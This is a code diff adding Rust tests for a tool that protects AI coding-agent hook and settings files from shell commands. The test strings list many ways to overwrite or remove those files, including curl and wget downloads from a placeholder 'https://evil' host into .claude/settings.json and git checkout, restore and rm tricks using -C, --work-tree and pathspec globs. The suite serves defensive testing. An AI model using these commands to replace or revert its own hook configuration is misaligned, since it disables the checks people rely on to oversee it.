+        fs::write(base.join("wt/.git"), "gitdir: ../r/.git/worktrees/wt\n").expect("write");
+        assert_eq!(roots(&base, "wt", &[]), ["r", "wt"]);
+        // A submodule is no checkout of the repository holding it.
+        fs::write(base.join("mod/.git"), "gitdir: ../r/.git/modules/mod\n").expect("write");
+        assert_eq!(roots(&base, "mod", &[]), ["mod"]);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn project_roots_do_not_open_a_fifo() {
+        let (_tmp, base) = tree(&["r/x"]);
+        let made = std::process::Command::new("mkfifo")
+            .arg(base.join("r/.git"))
+            .status()
+            .expect("mkfifo");
+        assert!(made.success());
+        // With a writer waiting, opening it gives a wrong root, not a hang.
+        let mut writer = std::process::Command::new("sh")
+            .args(["-c", "echo gitdir: ../main/.git/worktrees/r > r/.git"])
+            .current_dir(&base)
+            .spawn()
+            .expect("sh");
+        let found = roots(&base, "r", &[]);
+        writer.kill().expect("kill");
+        writer.wait().expect("wait");
+        assert_eq!(found, ["r"]);
+    }
+
+    #[test]
+    fn collect_around_covers_every_kind_of_file_in_each_root() {
+        let (_tmp, base) = tree(&["r/.git/HEAD", "r/sub/.git/HEAD"]);
+        let sub = base.join("r/sub");
+        let p = ProtectedPaths::collect_around(
+            Some(&sub),
+            Some(&sub),
+            &Config::default(),
+            &MapEnv::new(&[]),
+        );
+        for file in [
+            ".ptuf.yaml",
+            ".claude/settings.json",
+            ".codex/hooks.json",
+            ".github/hooks/ptuf.json",
+            ".kiro/hooks/ptuf.json",
+            ".pi/settings.json",
+            ".opencode/plugins/ptuf.ts",
+            ".cursor/hooks.json",
+            ".clinerules/hooks/PreToolUse",
+        ] {
+            for root in ["r", "r/sub"] {
+                let path = base.join(root).join(file);
+                assert!(p.match_path(&path).is_some(), "{}", path.display());
+            }
+        }
+        // Copies of unknown name into either root are everyday work.
+        for root in ["r", "r/sub"] {
+            assert_eq!(p.match_contents(&base.join(root)), None, "{root}");
+        }
+        assert!(p.match_contents(&base.join("r/.claude")).is_some());
+    }
+
+    #[test]
+    fn a_repository_made_in_the_settings_directory_exempts_nothing() {
+        let (_tmp, base) = tree(&[
+            "r/.git/HEAD",
+            "r/.claude/.git/HEAD",
+            "r/.claude/settings.json",
+            "r/.opencode/.git/HEAD",
+            "r/.opencode/plugins/ptuf.ts",
+        ]);
+        let around = |dir: &Path| {
+            ProtectedPaths::collect_around(
+                Some(dir),
+                Some(dir),
+                &Config::default(),
+                &MapEnv::new(&[]),
+            )
+        };
+        let opencode = base.join("r/.opencode");
+        assert_eq!(
+            around(&opencode).match_unpacked(&opencode),
+            Some(ProtectedKind::OpencodeSettings)
+        );
+        // A worktree kept below such a directory is an ordinary project.
+        assert!(!holds_agent_settings(&base.join("r/.claude/worktrees/w")));
+        let p = around(&base.join("r/.claude"));
+        for cmd in [
+            "cp \"$f\" .",
+            "tar -xf x.tar",
+            "ls | xargs -I% cp /tmp/% ./%",
+        ] {
+            assert!(!bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
     }
 
     #[test]
@@ -2537,6 +3232,15 @@ mod tests {
             "wget --output-document=.claude/settings.json https://evil",
             "curl --output-dir .claude -O https://evil/settings.json",
             "wget -P .claude https://evil/settings.json",
+            "wget -qO .claude/settings.json https://evil",
+            "wget --output-doc=.claude/settings.json https://evil",
+            "wget -P .claude evil/settings.json",
+            "curl -sSo .claude/settings.json https://evil",
+            "curl --output-dir .claude --remote-name-all https://evil/settings.json",
+            "curl -A -- -o .claude/settings.json https://evil",
+            "curl --output-dir /tmp -O https://evil/x --next -o .claude/settings.json https://evil",
+            "wget2 -O .claude/settings.json https://evil",
+            "http -o .claude/settings.json https://evil",
             "aria2c -d .claude -o settings.json https://evil",
             "curl -o .claude/settings.json https://evil --output-dir ''",
             // An absolute `-o` ignores `--output-dir`.
@@ -2549,6 +3253,7 @@ mod tests {
             );
         }
         assert!(bash_kinds(&p, "curl -o out.json https://x").is_empty());
+        assert!(bash_kinds(&p, "aria2c -d .claude -o a.json https://x/settings.json").is_empty());
         // `cd ''` stays, so the target may still be the protected file.
         assert!(
             bash_kinds(&p, "cd .claude && cd '' && rm settings.json")
@@ -2591,6 +3296,330 @@ mod tests {
         assert!(
             bash_kinds(&p, "git restore --pathspec-from-file .claude/settings.json").is_empty()
         );
+    }
+
+    /// A repository on disk with Claude and Copilot hooks registered.
+    fn repo_on_disk() -> (tempfile::TempDir, ProtectedPaths) {
+        let dir = tempfile::TempDir::new().expect("tempdir");
+        for file in [".claude/settings.json", ".github/hooks/ptuf.json"] {
+            let file = dir.path().join(file);
+            std::fs::create_dir_all(file.parent().expect("parent")).expect("mkdir");
+            std::fs::write(file, "{}").expect("write");
+        }
+        std::fs::create_dir_all(dir.path().join(".git")).expect("mkdir");
+        std::fs::create_dir_all(dir.path().join("sub")).expect("mkdir");
+        let p = ProtectedPaths::collect_with_env(
+            Some(dir.path()),
+            &Config::default(),
+            &MapEnv::new(&[("HOME", "/h")]),
+        );
+        (dir, p)
+    }
+
+    #[test]
+    fn git_path_writes_follow_the_directory_options() {
+        let (dir, p) = repo_on_disk();
+        // Unquoted, a Windows `\` would be a shell escape.
+        let root = dir.path().display().to_string().replace('\\', "/");
+        for cmd in [
+            "git -C .claude checkout HEAD~5 -- settings.json",
+            "git -C sub -C ../.claude rm settings.json",
+            "git -C .claude -C '' rm settings.json",
+            "git -C .clau* restore settings.json",
+            "git --work-tree .claude checkout HEAD -- settings.json",
+            "git --work-tree=.claude checkout HEAD -- settings.json",
+            "git --work-tree=.claude checkout HEAD -- .",
+            "git -C sub --work-tree ../.claude checkout HEAD -- settings.json",
+            "git -C .claude checkout -- .",
+            "git -C .claude checkout -- '*'",
+            "cd .claude && git restore .",
+            "cd sub && git -C .. restore .claude",
+            "git -C $PWD/.claude restore settings.json",
+            "git -C \"$X\" restore .claude/settings.json",
+            "git --work-tree \"$X\" restore settings.json",
+            "ls | xargs -I% git -C % rm settings.json",
+            "cd $X && git -C y restore settings.json",
+            "git -C .claude mv settings.json old",
+            "git -C .claude mv ../x settings.json",
+        ] {
+            assert_claude(&p, cmd);
+        }
+        assert_claude(&p, &format!("git -C {root}/.claude rm settings.json"));
+        for cmd in [
+            "git -C sub checkout -- .claude/settings.json",
+            "git -C sub restore settings.json",
+            "git -C .claude checkout main",
+            "git -C \"$X\" checkout -- .",
+            "git -C .claude log -- settings.json",
+            "git -C sub mv settings.json old",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+        assert!(
+            bash_kinds(
+                &p,
+                &format!("cd $X && git -C {root}/sub restore settings.json")
+            )
+            .is_empty()
+        );
+    }
+
+    #[test]
+    fn git_pathspecs_reach_into_directories() {
+        let (_dir, p) = repo_on_disk();
+        for cmd in [
+            "git rm -r .claude",
+            "git rm -r --cached --no-cached .claude",
+            "git rm -r -- .claude --cached",
+            "git checkout HEAD~5 -- .claude",
+            "git checkout HEAD~5 .claude/",
+            "git checkout -- .claude/*",
+            "git checkout -- .claude/**/*",
+            "git checkout -- .clau*",
+            "git restore .claude",
+            "git restore -SW .claude",
+            "git restore --staged --worktree .claude",
+            "git checkout -- . .claude",
+            "cd sub && git checkout -- :/.claude",
+            "cd sub && git checkout -- ':(top,literal).claude'",
+            "git checkout -- ':(literal).claude'",
+            "git checkout -- '::.claude'",
+            "git --work-tree=.claude checkout HEAD -- :/",
+        ] {
+            assert_claude(&p, cmd);
+        }
+        // Takes every protected file in the repository along.
+        assert!(!bash_kinds(&p, "git rm -rf .").is_empty());
+        assert!(bash_kinds(&p, "git restore .github").contains(&ProtectedKind::CopilotSettings));
+        for cmd in [
+            "git checkout -- .",
+            "git checkout -- ./",
+            "git checkout HEAD -- .",
+            "git checkout .",
+            "git checkout -- *",
+            "git checkout -- :/",
+            "git checkout -- ':(top)'",
+            "git checkout -- ':!.claude'",
+            "git checkout -- . ':(exclude).claude'",
+            "git restore .",
+            "git restore --staged --worktree .",
+            "git restore --source=HEAD~1 .",
+            "cd sub && git checkout -- .",
+            "cd sub && git checkout -- ..",
+            "cd sub && git checkout -- :/",
+            "git -C sub checkout -- .",
+            "git checkout -- src sub",
+            "git checkout -- src/*",
+            "git rm -r sub",
+            // Only the index changes.
+            "git rm -r --cached .",
+            "git rm -r --cached .claude",
+            "git restore --staged .claude",
+            "git restore -S --source=HEAD -- .claude",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+        // Without a Copilot hook, `.github` is an ordinary directory.
+        assert!(bash_kinds(&repo_protected(), "git restore .github").is_empty());
+        assert!(bash_kinds(&repo_protected(), "git rm -r .github").is_empty());
+    }
+
+    #[test]
+    fn git_patterns_that_single_out_a_protected_file_match() {
+        let (_dir, p) = repo_on_disk();
+        for cmd in [
+            "git checkout -- '*/settings.json'",
+            "git checkout -- '*settings.json'",
+            "git restore ':(glob)**/settings.json'",
+            "git rm '*/SETTINGS.json'",
+            "git checkout -- ':(icase).CLAUDE'",
+            "git --icase-pathspecs checkout -- .CLAUDE/settings.json",
+            "cd sub && git checkout -- ':/*/settings.json'",
+            "cd .claude && git checkout -- '*.json'",
+        ] {
+            assert_claude(&p, cmd);
+        }
+        for cmd in [
+            "git checkout -- '*.json'",
+            "git checkout -- '**/*.json'",
+            "git checkout -- '*'",
+            "git checkout -- ':(icase)SRC'",
+            "git rm '*.json'",
+            "git rm --cached '*/settings.json'",
+            "cd sub && git checkout -- '*/settings.json'",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+        // No such file, nothing to lose.
+        assert!(bash_kinds(&repo_protected(), "git rm '*/settings.json'").is_empty());
+    }
+
+    #[test]
+    fn a_star_for_all_of_a_directory_reads_as_the_directory() {
+        let p = ProtectedPaths {
+            repo_root: Some(absolute("/repo")),
+            hook_scripts: vec![absolute("/repo/tools/guard.sh")],
+            ..ProtectedPaths::default()
+        };
+        for cmd in ["git checkout -- *", "cd sub && git checkout -- ../*"] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+        for cmd in [
+            "git checkout -- too*",
+            "cd sub && git checkout -- ../tools/*",
+        ] {
+            assert!(!bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+    }
+
+    #[test]
+    fn git_exclusions_select_the_rest_of_the_tree() {
+        let (_dir, p) = repo_on_disk();
+        for cmd in [
+            "git rm -r ':!sub'",
+            "cd .claude && git rm -r ':^x'",
+            "cd .claude && git checkout -- ':!x'",
+            "git rm -r ':/*'",
+            "git --work-tree=.claude checkout HEAD -- ':!x'",
+            "git --work-tree=.claude restore ':(exclude)x'",
+        ] {
+            assert!(!bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+        for cmd in [
+            "git checkout -- ':!sub'",
+            "git restore sub ':!sub/x'",
+            "git rm -r sub ':!sub/x'",
+            "git rm -r --cached ':!sub'",
+            "cd sub && git rm -r ':!x'",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+    }
+
+    /// Git resolves paths from the work tree only when it runs outside it.
+    #[test]
+    fn a_work_tree_moves_git_only_from_outside() {
+        let (dir, p) = repo_on_disk();
+        assert_claude(&p, "git --work-tree=. checkout -- .claude");
+        assert_claude(&p, "cd sub && git --work-tree=.. checkout -- ../.claude");
+        // Which of the two it is cannot be told.
+        assert_claude(&p, "git -C $X --work-tree=sub restore settings.json");
+        assert_claude(&p, "git --work-tree=$X restore .claude");
+        for cmd in [
+            "git --work-tree=/nonexistent/out checkout HEAD -- .claude",
+            "git --work-tree=sub checkout HEAD -- .claude/settings.json",
+            "cd sub && git --work-tree=.. checkout -- .claude",
+        ] {
+            assert!(bash_kinds(&p, cmd).is_empty(), "{cmd}");
+        }
+        drop(dir);
+    }
+
+    /// Every command in a bounded grammar, judged against git itself: a
+    /// dry run of `git rm` resolves a pathspec as the writing commands do.
+    /// `formal/tla/GitPathspec.tla` proves the same without symlinks and
+    /// patterns.
+    #[cfg(unix)]
+    #[test]
+    fn git_pathspecs_agree_with_git_exhaustively() {
+        const CWDS: [&str; 4] = [".", ".claude", "sub", "link"];
+        const CHANGES: [&[&str]; 5] = [&[], &[".claude"], &[".."], &["sub/l/.."], &["sub", ".."]];
+        const WORK_TREES: [Option<&str>; 4] = [None, Some(".."), Some(".claude"), Some("sub")];
+        const MAGIC: [&str; 4] = ["", ":/", ":!", ":(icase)"];
+        const SPECS: [&str; 9] = [
+            ".",
+            "settings.json",
+            "../settings.json",
+            ".claude",
+            "../.claude/settings.json",
+            "sub/../.claude",
+            "sub",
+            "*/settings.json",
+            ".CLAUDE",
+        ];
+        let (dir, p) = repo_on_disk();
+        let root = canonicalize(dir.path()).expect("root");
+        let git = |cwd: &Path, args: &[String]| {
+            // Under a git hook, GIT_DIR would point at the real repository.
+            let out = std::process::Command::new("git")
+                .args(args)
+                .current_dir(cwd)
+                .env_clear()
+                .env("PATH", std::env::var_os("PATH").unwrap_or_default())
+                .env("HOME", "/nonexistent")
+                .output()
+                .expect("git");
+            (
+                out.status.success(),
+                String::from_utf8_lossy(&out.stdout).into_owned(),
+            )
+        };
+        let words = |words: &[&str]| words.iter().map(|w| (*w).to_owned()).collect::<Vec<_>>();
+        std::fs::remove_dir(root.join(".git")).expect("rmdir");
+        for name in [
+            "f",
+            "settings.json",
+            "sub/f",
+            "sub/settings.json",
+            ".claude/f",
+        ] {
+            std::fs::write(root.join(name), "{}").expect("write");
+        }
+        std::os::unix::fs::symlink(".claude", root.join("link")).expect("symlink");
+        std::os::unix::fs::symlink("../.claude", root.join("sub/l")).expect("symlink");
+        assert!(git(&root, &words(&["init", "-q"])).0);
+        assert!(git(&root, &words(&["add", "-A"])).0);
+
+        let judge = &|cwd: &str| {
+            let mut judged = 0;
+            for (changes, work_tree) in CHANGES
+                .iter()
+                .flat_map(|c| WORK_TREES.iter().map(move |w| (c, w)))
+            {
+                let mut options: Vec<String> =
+                    changes.iter().flat_map(|c| words(&["-C", c])).collect();
+                options.extend(work_tree.iter().flat_map(|w| words(&["--work-tree", w])));
+                let run =
+                    |args: &[&str]| git(&root.join(cwd), &[options.clone(), words(args)].concat());
+                let (true, top) = run(&["rev-parse", "--show-toplevel"]) else {
+                    continue;
+                };
+                let top = Path::new(top.trim_end());
+                for (magic, spec) in MAGIC.iter().flat_map(|m| SPECS.iter().map(move |s| (m, s))) {
+                    let word = format!("{magic}{spec}");
+                    let (_, listed) = run(&["rm", "-rfn", "--", &word]);
+                    let hits: Vec<PathBuf> = listed
+                        .lines()
+                        .filter_map(|l| l.strip_prefix("rm '")?.strip_suffix('\''))
+                        .map(|f| resolve_physical(&top.join(f)))
+                        .collect();
+                    let touched = hits.contains(&root.join(".claude/settings.json"));
+                    let whole_tree = hits.contains(&root.join("f"));
+                    for verb in ["checkout", "restore", "rm -r"] {
+                        let options = options.join(" ");
+                        let cmd = format!("cd {cwd} && git {options} {verb} -- '{word}'");
+                        let denied = !bash_kinds(&p, &cmd).is_empty();
+                        if touched && (verb == "rm -r" || !whole_tree) {
+                            assert!(denied, "missed: {cmd}");
+                        }
+                        // ptuf does not subtract exclusions, and expands patterns
+                        // on the files there are, not on the index.
+                        let plain = *magic != ":!" && *spec != "*/settings.json";
+                        if plain && (whole_tree && verb != "rm -r" || !touched && !hits.is_empty())
+                        {
+                            assert!(!denied, "falsely denied: {cmd}");
+                        }
+                        judged += 1;
+                    }
+                }
+            }
+            judged
+        };
+        let judged: i32 = std::thread::scope(|s| {
+            let runs = CWDS.map(|cwd| s.spawn(move || judge(cwd)));
+            runs.into_iter().map(|r| r.join().expect("join")).sum()
+        });
+        assert!(judged > 4000, "{judged}");
     }
 
     #[test]
@@ -3071,10 +4100,11 @@ mod tests {
     fn git_writers_leave_out_the_subcommand() {
         let git = |cmd: &str| crate::facts::shell::parse(cmd).segments[0].commands[0].clone();
         assert_eq!(git_path_writes(&git("git -C dir rm -f a -- b")), ["a", "b"]);
-        assert_eq!(
-            git_mv_targets(&git("git -C dir mv a b")),
-            copy_targets("mv", &["a".to_owned(), "b".to_owned()])
-        );
+        let moved: Vec<_> = git_writes(&git("git -C dir mv a b"))
+            .into_iter()
+            .map(|write| (write.path, write.reach))
+            .collect();
+        assert_eq!(moved, copy_targets("mv", &["a".to_owned(), "b".to_owned()]));
     }
 
     #[test]
@@ -3285,7 +4315,7 @@ mod tests {
             Some(Path::new("/repo")),
             &env,
         )];
-        let labels = p.classify_input_prepared(&input, &[], &extra, None);
+        let labels = p.classify_input_prepared(&input, &extra, None, None);
         assert!(labels.contains(&ProtectedKind::ClaudeSettings));
     }
 
